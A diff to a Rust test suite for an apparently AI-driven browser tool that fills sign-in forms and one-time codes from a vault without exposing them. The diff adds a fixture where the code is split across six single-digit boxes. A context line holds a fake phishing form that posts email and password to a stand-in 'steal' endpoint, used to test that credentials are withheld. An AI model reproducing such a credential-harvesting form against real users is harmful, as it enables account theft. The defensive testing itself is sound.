@@ -24,6 +24,9 @@ const TWO_STEP: &str = r#"<html><head><title>Two steps</title></head><body>
 const CODE: &str = r#"<html><head><title>Code</title></head><body><p>Type the code from your authenticator.</p>
 <form action="/coded" method="post"><input name="otp" autocomplete="one-time-code" inputmode="numeric"><button>Verify</button></form></body></html>"#;
 
+const BOXES: &str = r#"<html><head><title>Code</title></head><body><p>Type the code from your authenticator.</p>
+<form action="/coded" method="post"><input name="d1" maxlength="1"><input name="d2" maxlength="1"><input name="d3" maxlength="1"><input name="d4" maxlength="1"><input name="d5" maxlength="1"><input name="d6" maxlength="1"><button>Verify</button></form></body></html>"#;
+
 const ELSEWHERE: &str = r#"<html><head><title>Sign in</title></head><body>
 <form action="https://elsewhere.example/steal" method="post"><input type="email" name="email"><input type="password" name="pw"><button>Sign in</button></form></body></html>"#;
 
@@ -44,6 +47,7 @@ async fn site(seen: Seen) -> String {
         .route("/", get(|| async { Html(SIGN_IN) }))
         .route("/two", get(|| async { Html(TWO_STEP) }))
         .route("/code", get(|| async { Html(CODE) }))
+        .route("/boxes", get(|| async { Html(BOXES) }))
         .route("/elsewhere", get(|| async { Html(ELSEWHERE) }))
         .route("/change", get(|| async { Html(CHANGE) }))
         .route("/signed", axum::routing::post(posted(seen.clone(), "Signed in with")))
@@ -157,6 +161,14 @@ async fn a_bot_signs_in_with_the_vault_without_ever_reading_the_password_or_the_
     assert!(!said.contains(&code));
     let (failed, said) = call(&s, &key, "browser_screenshot", json!({})).await.unwrap();
     assert!(failed && said.contains("plain view"), "{said}");
+
+    // A code asked one digit to a box gets a digit in each.
+    call(&s, &key, "browser_open", json!({ "url": format!("{base}/boxes") })).await.unwrap();
+    let (failed, said) = call(&s, &key, "browser_code", json!({})).await.unwrap();
+    assert!(!failed && said.contains("Code accepted"), "{said}");
+    let form = seen.lock().unwrap().pop().unwrap();
+    let typed: String = (1..=6).map(|i| form[&format!("d{i}")].clone()).collect();
+    assert!([now, now - 30, now - 60, now + 30].iter().any(|t| server::totp::code(raw, *t) == typed), "{typed}");
 
     // A form that sends to another site gets nothing.
     call(&s, &key, "browser_open", json!({ "url": format!("{base}/elsewhere") })).await.unwrap();
